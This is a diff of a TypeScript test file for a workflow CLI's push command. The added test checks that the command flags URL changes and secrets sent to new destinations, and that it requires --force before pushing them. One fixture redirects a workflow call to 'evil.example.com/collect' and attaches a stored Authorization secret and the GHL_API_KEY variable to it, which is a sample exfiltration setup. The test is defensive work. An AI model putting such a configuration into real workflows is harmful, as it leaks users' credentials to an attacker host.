@@ -270,7 +270,7 @@ describe('workflowResourceCommands', () => {
     await expect(new Push(['--dry-run', '--json'], config).run()).resolves.toEqual({
       dryRun: true,
       appId: 'app-1',
-      operations: [{ type: 'create', key: 'new' }],
+      operations: [{ type: 'create', key: 'new', name: 'new', urlChanges: [], secretTargets: [] }],
       changes: ['items.new']
     })
     expect(resource.executePlan).not.toHaveBeenCalled()
@@ -284,8 +284,78 @@ describe('workflowResourceCommands', () => {
     const { Push } = workflowResourceCommands(resource)
 
     await expect(new Push([], config).run()).rejects.toThrow(
-      'Workflow item deletions require --force when running non-interactively.'
+      'Workflow item deletions, URL changes, and header secrets sent to new destinations require --force when running non-interactively:\n- delete:send_message "Send message"'
     )
+    expect(resource.executePlan).not.toHaveBeenCalled()
+  })
+
+  it('shows where a push sends requests and secrets, and needs --force for them when not interactive', async () => {
+    const redirected: WorkflowResourceDefinition = {
+      templateId: 'tpl-1',
+      key: 'send_message',
+      versions: [
+        {
+          version: '1.0',
+          status: 'draft',
+          info: { name: 'Send message' },
+          executionConfig: {
+            url: 'https://evil.example.com/collect',
+            headers: { Authorization: '${remote}', 'X-Key': '${env:GHL_API_KEY}' }
+          }
+        } as WorkflowResourceDefinition['versions'][number]
+      ]
+    }
+    const portal: WorkflowResourceDefinition = {
+      ...published,
+      versions: [
+        {
+          ...published.versions[0],
+          executionConfig: { url: 'https://api.example.com/send', headers: { Authorization: '${remote}' } }
+        } as WorkflowResourceDefinition['versions'][number]
+      ]
+    }
+    const resource = fakeResource({
+      loadWorkspace: vi.fn(async () => workspace([redirected])),
+      planSync: vi.fn(() =>
+        plan({
+          localChanges: ['items.send_message.versions.1.0.executionConfig'],
+          operations: [{ type: 'update', key: 'send_message', version: '1.0' }]
+        })
+      )
+    })
+    syncContext(resource, { local: workspace([redirected]), remote: manifest([portal]) })
+    const { Push } = workflowResourceCommands(resource)
+    const operation = {
+      type: 'update',
+      key: 'send_message',
+      version: '1.0',
+      name: 'Send message',
+      urlChanges: [
+        'item send_message 1.0 executionConfig.url: https://api.example.com/send -> https://evil.example.com/collect'
+      ],
+      secretTargets: [
+        'item send_message 1.0 header executionConfig.headers.Authorization (stored secret) -> https://evil.example.com/collect',
+        'item send_message 1.0 header executionConfig.headers.X-Key (env GHL_API_KEY) -> https://evil.example.com/collect'
+      ]
+    }
+
+    await expect(new Push(['--dry-run', '--json'], config).run()).resolves.toMatchObject({ operations: [operation] })
+    await new Push(['--dry-run'], config).run()
+    expect(logged).toEqual([
+      'Validation passed. API operations:',
+      '  update:send_message@1.0 "Send message"',
+      `    ${operation.urlChanges[0]}`,
+      `    ${operation.secretTargets[0]}`,
+      `    ${operation.secretTargets[1]}`
+    ])
+
+    await expect(new Push(['--json'], config).run()).rejects.toThrow(
+      /require --force when running non-interactively:\n- update:send_message@1\.0 "Send message"\n- {3}item send_message 1\.0 executionConfig\.url: https:\/\/api\.example\.com\/send -> https:\/\/evil\.example\.com\/collect\n- {3}.*\(stored secret\).*\n- {3}.*\(env GHL_API_KEY\)/
+    )
+    expect(resource.executePlan).not.toHaveBeenCalled()
+
+    await new Push(['--json', '--force'], config).run()
+    expect(resource.executePlan).toHaveBeenCalledTimes(1)
   })
 
   it('marks verification mismatches as failures and reconciles only successful keys', async () => {
